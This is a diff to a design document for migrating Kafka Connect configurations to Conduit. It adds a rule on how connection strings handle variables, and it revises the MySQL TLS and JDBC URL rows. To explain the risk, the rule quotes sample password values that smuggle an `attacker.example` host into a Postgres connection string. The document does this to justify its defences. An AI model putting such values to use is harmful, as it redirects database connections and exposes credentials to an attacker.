@@ -203,6 +203,18 @@ The tables follow in _Mapping tables_. Conventions used in all of them:
   **U** = unsupported (non-blocking, warning), **U!** = unsupported and blocking.
 - "Target" names the Conduit setting. `src.` is the source connector, `dst.` the destination, `proc.` a processor.
 - Secrets follow the base document's _Secrets_ section and are not repeated per row.
+- **Connection strings (2026-12-04).** A variable is never substituted into one part of a connection string
+  (a Postgres `url` in URL or keyword/value form, a MySQL `dsn`). Conduit expands `${VAR}` at pipeline start
+  without encoding, so a legitimate password with `@`, `/`, `?`, a space or a quote changed the host: with pgx
+  v5.11.0, `postgres://u:${P}@db/shop` and `P=x@attacker.example:5432/shop?application_name=` connect to
+  `attacker.example`, and so do `password=${P}` and `P=a host=attacker.example`. When any part is not known to
+  migrate (a credential, which is always a variable, a config-provider reference, or a MySQL `tls` that the
+  config did not decide), the whole setting is one variable, `KC_<ID>_<SIDE>_<SETTING>` (the name the
+  required-settings check gives it). A non-blocking `kc.setting_required` note and `secrets.env.template` give
+  the string's shape with a `{key}` placeholder per unknown part and how to encode it, and never a value. A
+  connection string composed from literals only is refused (blocking `kc.key_unsupported`) when it holds a `$`,
+  which Conduit would read as a variable. The egress policy vets the expanded value
+  (`engineSettingsResolver.resolveSettings`, `pkg/conduit/hardening.go`).
 - Keys common to every Kafka Connect connector (`name`, `connector.class`, `tasks.max`, `transforms*`,
   `predicates*`, `key.converter`/`value.converter`/`header.converter`, `errors.*`, `topics`, `topics.regex`,
   `*.override.*`, `topic.creation.*`, `exactly.once.support` and friends) are in the shared table and are not
@@ -506,10 +518,10 @@ properties plus the keys that page names outside its tables. Where it differs fr
 
 - **`database.ssl.mode`.** Only `disabled` is translated (`tls=false`). The other modes are `unsupported` and
   blocking, not "A!", because nothing is written for them. Whenever TLS is not decided (any other mode, or the key
-  absent, which is `preferred`), the `tls` parameter of the assembled `dsn` is a variable
-  (`KC_<ID>_SOURCE_TLS`), so a pipeline never starts on the driver's plaintext default. The v0.6.0 source passes
-  the dsn's TLS to the binlog connection (`common/utils.go`, `buildCanalConfig`), but no `tls` value is verified
-  here to match a Debezium mode, so migrate does not pick one.
+  absent, which is `preferred`), the `tls` parameter is the operator's to write: the `dsn` is one variable
+  (`KC_<ID>_SOURCE_DSN`, see _Connection strings_), so a pipeline never starts on the driver's plaintext default.
+  The v0.6.0 source passes the dsn's TLS to the binlog connection (`common/utils.go`, `buildCanalConfig`), but
+  no `tls` value is verified here to match a Debezium mode, so migrate does not pick one.
 - **`database.include.list` and `table.include.list`.** The connector reads one database, the one in its `dsn`.
   `database.include.list` (one literal lowercase database) and the database part of `table.include.list` entries
   set it; they must agree. The source applies each `tables` entry as an **unanchored** regular expression to bare
@@ -609,8 +621,8 @@ fetched docs correct four rows):
   host, port, database, user, password and the TLS parameter are translated; any other URL parameter, several
   hosts, or another database makes `connection.url` blocking with `kc.key_unsupported` (not
   `kc.connector_class_unsupported`: the class is known and a pipeline is still written, stopped). A password in
-  the URL query is a variable. For `mysql` the `tls` parameter of the `dsn` is a variable unless the URL says
-  `sslMode=DISABLED` or `useSSL=false`, as for Debezium MySQL.
+  the URL query is a secret. A password, or a `mysql` `tls` that the URL does not decide with
+  `sslMode=DISABLED` or `useSSL=false`, makes the whole `url`/`dsn` one variable (see _Connection strings_).
 - **`delete.enabled` (corrects the table).** Kafka Connect with `delete.enabled=false` does not ignore a tombstone:
   it fails the task (Confluent docs, "Delete mode"). The Kafka source emits every record as a create, and a
   tombstone arrives as a create with an empty payload, which the `postgres` destination rejects with
